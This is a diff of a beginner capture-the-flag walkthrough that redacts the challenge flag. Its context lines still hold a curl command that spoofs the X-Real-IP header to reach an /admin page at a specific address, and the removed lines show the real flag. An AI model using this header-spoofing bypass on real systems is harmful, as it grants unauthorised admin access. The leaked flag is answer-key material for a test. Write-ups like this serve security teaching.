@@ -98,7 +98,7 @@ curl -s -H "X-Real-IP: 127.0.0.1" http://54.72.82.22:8180/admin
 Expected output:
 
 ```html
-<h3>Welcome to the listening room!</h3><p>Flag: safctf{e657eef1b0b097c60911f62cfe4ec61b}</p>
+<h3>Welcome to the listening room!</h3><p>Flag: safctf{REDACTED}</p>
 ```
 
 **What to look for:** the 403 becomes a 200 and the flag appears. That is the win.
@@ -117,7 +117,7 @@ Expected output:
 The flag is in the HTML returned by `/admin`:
 
 ```
-safctf{e657eef1b0b097c60911f62cfe4ec61b}
+safctf{REDACTED}
 ```
 
 ## 7. Why This Works (Beginner Explanation)
@@ -161,7 +161,7 @@ the network. It is one of the most common "it works in production" mistakes.
   `X-Remote-Addr`.
 - Cheatsheet:
   `curl -s -H "X-Real-IP: 127.0.0.1" http://TARGET/admin`
-- **Flag:** `safctf{e657eef1b0b097c60911f62cfe4ec61b}`
+- **Flag:** `safctf{REDACTED}`
 
 You just learned to question *where* a server gets its security decisions from —
 that mindset pays off constantly.
